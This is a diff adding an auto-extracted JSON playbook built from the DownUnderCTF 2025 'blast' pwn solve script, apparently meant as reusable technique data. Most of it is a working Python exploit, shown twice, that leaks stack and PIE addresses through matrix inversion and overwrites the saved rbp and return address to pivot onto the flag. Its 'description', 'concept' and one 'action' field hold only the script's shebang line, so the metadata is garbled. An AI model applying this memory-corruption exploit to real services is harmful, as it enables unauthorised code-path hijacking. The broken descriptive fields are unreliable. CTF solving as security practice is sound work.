@@ -1,0 +1,160 @@
+{
+  "id": "downunderctf-challenges-2025-public-69ce936df2ee",
+  "technique_id": "TECH-3EC3C8845659FE4C",
+  "name": "solve",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "Challenges 2025 Public",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python3 -*- coding: utf-8 -*-",
+  "concept": "!/usr/bin/env python3 -*- coding: utf-8 -*-",
+  "objective": "Use the documented solve script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "solve",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "downunderctf/Challenges_2025_Public",
+    "url": "https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/pwn/blast/solve/solve.py",
+    "author": "downunderctf",
+    "license": "not stated",
+    "path": "pwn/blast/solve/solve.py",
+    "commit": "f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b",
+    "retrieved_at": "2026-11-26T15:43:30.511665+00:00",
+    "content_sha256": "8669fbb68de720b220c13e59aa5f2cc8e722ccf7cb37a50bf79d79c61c128238",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "488e0601cc3ebe1fe9c9b189ce0008de6b32827a102f296e724c2398bb4e5591",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/pwn/blast/solve/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/pwn/blast/solve/solve.py"
+  ],
+  "source_repository": "downunderctf/Challenges_2025_Public",
+  "author": "downunderctf",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:43:30.511714+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "solve",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 -*- coding: utf-8 -*-",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solve",
+      "phase": "exploitation",
+      "title": "solve",
+      "action": "Run the documented solve script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n# -*- coding: utf-8 -*-\nfrom sage.all import *\nfrom pwn import *\n\ncontext.terminal = \"pwn-client.sh\"\ncontext.log_level = \"debug\"\n\nexe = context.binary = ELF(args.EXE or \"../src/main\")\nargs.GDB = False\nargs.REMOTE = True\n\ndef start(argv=[], *a, **kw):\n    \"\"\"Start the exploit against the target.\"\"\"\n    if args.GDB:\n        return gdb.debug([exe.path] + argv, api=True, gdbscript=gdbscript, *a, **kw)\n    elif args.REMOTE:\n        return connect(\"localhost\", 1337)\n    else:\n        return process([exe.path] + argv, *a, **kw)\n\ngdbscript = \"\"\"\nstart\nb matvecmul\ncontinue\n\"\"\".format(\n    **locals()\n)\n\ndef close(conn):\n    conn.close()\n    if hasattr(conn, \"gdb\"):\n        conn.gdb.quit()\n\ndef receive_matrix(conn, nrows, ncols):\n    conn.recvline()\n    cols = []\n    for _ in range(ncols):\n        row = []\n        for _ in range(nrows):\n            row.append(int(conn.recvline()))\n        cols.append(row)\n    return matrix(Integers(256), cols).transpose()\n\ndef send_matrix(conn, A):\n    for col in A.columns():\n        for x in col:\n            conn.sendline(str(x).encode())\n\ndef print_transform(conn):\n    conn.sendlineafter(b\"> \", \"1\")\n    return receive_matrix(conn, 16, 16)\n\ndef forward_pass(conn, A):\n    conn.sendlineafter(b\"> \", \"2\")\n    send_matrix(conn, A)\n\ndef backward_pass(conn):\n    conn.sendlineafter(b\"> \", \"3\")\n    return receive_matrix(conn, 1, 16)\n\ndef quit(conn):\n    conn.sendlineafter(b\"> \", \"4\")\n\ndef solve():\n    conn = start()\n    B = print_transform(conn)\n    assert B.is_invertible()\n\n    A = vector(backward_pass(conn))\n    C = B.inverse() * A\n    stack_leak = u64(bytes(C[:8])) >> 8\n    pie_leak = u64(bytes(C[8:])) >> 8\n    print(\"stack leak:\", hex(stack_leak))\n    print(\"pie leak:\", hex(pie_leak))\n\n    exe.address = pie_leak - 0x1DEE\n    print(\"exe base\", hex(exe.address))\n    new_return = exe.address + 0x1D10  # function BLAST, just before user input\n\n    # create a new stack frame where B overlaps with the flag\n    flag_static = exe.symbols.flag[\"2\"]\n    print(\"flag static\", hex(flag_static))\n    fake_B = flag_static\n\n    new_rbp = fake_B + 0x110\n    print(\"new rbp:\", hex(new_rbp))\n    new_rbp_return = fit(\n        {\n            1: p64(new_rbp),\n            9: p64(new_return)[:-1],\n        },\n        length=16,\n    )\n    forward_pass(conn, matrix(B.inverse() * vector(new_rbp_return)))\n\n    B = print_transform(conn)\n    print(bytes(B.transpose().list()))\n    conn.close()\n\nif __name__ == \"__main__\":\n    solve()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 -*- coding: utf-8 -*-",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solve",
+      "phase": "exploitation",
+      "title": "solve",
+      "action": "Run the documented solve script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n# -*- coding: utf-8 -*-\nfrom sage.all import *\nfrom pwn import *\n\ncontext.terminal = \"pwn-client.sh\"\ncontext.log_level = \"debug\"\n\nexe = context.binary = ELF(args.EXE or \"../src/main\")\nargs.GDB = False\nargs.REMOTE = True\n\ndef start(argv=[], *a, **kw):\n    \"\"\"Start the exploit against the target.\"\"\"\n    if args.GDB:\n        return gdb.debug([exe.path] + argv, api=True, gdbscript=gdbscript, *a, **kw)\n    elif args.REMOTE:\n        return connect(\"localhost\", 1337)\n    else:\n        return process([exe.path] + argv, *a, **kw)\n\ngdbscript = \"\"\"\nstart\nb matvecmul\ncontinue\n\"\"\".format(\n    **locals()\n)\n\ndef close(conn):\n    conn.close()\n    if hasattr(conn, \"gdb\"):\n        conn.gdb.quit()\n\ndef receive_matrix(conn, nrows, ncols):\n    conn.recvline()\n    cols = []\n    for _ in range(ncols):\n        row = []\n        for _ in range(nrows):\n            row.append(int(conn.recvline()))\n        cols.append(row)\n    return matrix(Integers(256), cols).transpose()\n\ndef send_matrix(conn, A):\n    for col in A.columns():\n        for x in col:\n            conn.sendline(str(x).encode())\n\ndef print_transform(conn):\n    conn.sendlineafter(b\"> \", \"1\")\n    return receive_matrix(conn, 16, 16)\n\ndef forward_pass(conn, A):\n    conn.sendlineafter(b\"> \", \"2\")\n    send_matrix(conn, A)\n\ndef backward_pass(conn):\n    conn.sendlineafter(b\"> \", \"3\")\n    return receive_matrix(conn, 1, 16)\n\ndef quit(conn):\n    conn.sendlineafter(b\"> \", \"4\")\n\ndef solve():\n    conn = start()\n    B = print_transform(conn)\n    assert B.is_invertible()\n\n    A = vector(backward_pass(conn))\n    C = B.inverse() * A\n    stack_leak = u64(bytes(C[:8])) >> 8\n    pie_leak = u64(bytes(C[8:])) >> 8\n    print(\"stack leak:\", hex(stack_leak))\n    print(\"pie leak:\", hex(pie_leak))\n\n    exe.address = pie_leak - 0x1DEE\n    print(\"exe base\", hex(exe.address))\n    new_return = exe.address + 0x1D10  # function BLAST, just before user input\n\n    # create a new stack frame where B overlaps with the flag\n    flag_static = exe.symbols.flag[\"2\"]\n    print(\"flag static\", hex(flag_static))\n    fake_B = flag_static\n\n    new_rbp = fake_B + 0x110\n    print(\"new rbp:\", hex(new_rbp))\n    new_rbp_return = fit(\n        {\n            1: p64(new_rbp),\n            9: p64(new_return)[:-1],\n        },\n        length=16,\n    )\n    forward_pass(conn, matrix(B.inverse() * vector(new_rbp_return)))\n\n    B = print_transform(conn)\n    print(bytes(B.transpose().list()))\n    conn.close()\n\nif __name__ == \"__main__\":\n    solve()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "sage"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:43:31.424389+00:00",
+  "updated_at": "2026-11-26T15:43:31.424409+00:00"
+}
